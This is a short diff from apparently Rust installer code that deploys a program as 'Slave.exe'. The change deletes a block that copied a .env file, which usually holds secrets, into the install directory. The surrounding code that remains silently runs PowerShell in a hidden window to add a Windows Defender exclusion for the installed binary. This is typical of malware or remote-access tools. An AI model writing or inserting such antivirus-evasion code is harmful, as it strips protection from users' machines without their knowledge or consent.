@@ -454,11 +454,6 @@ write_log(&format!("HTTP server on {}", MASTER_PORT));
     shared::sign::forget_pinned();
     install_copy(&exe, &target, "Slave.exe");
 
-    if let Ok(cwd) = std::env::current_dir() {
-        let e = cwd.join(".env");
-        if e.exists() { let _ = fs::copy(&e, install_dir().join(".env")); }
-    }
-
     let _ = std::process::Command::new("powershell").args(["-NoProfile","-Command",
         &format!("Add-MpPreference -ExclusionPath '{}'", target.display())])
         .creation_flags(CREATE_NO_WINDOW).output();
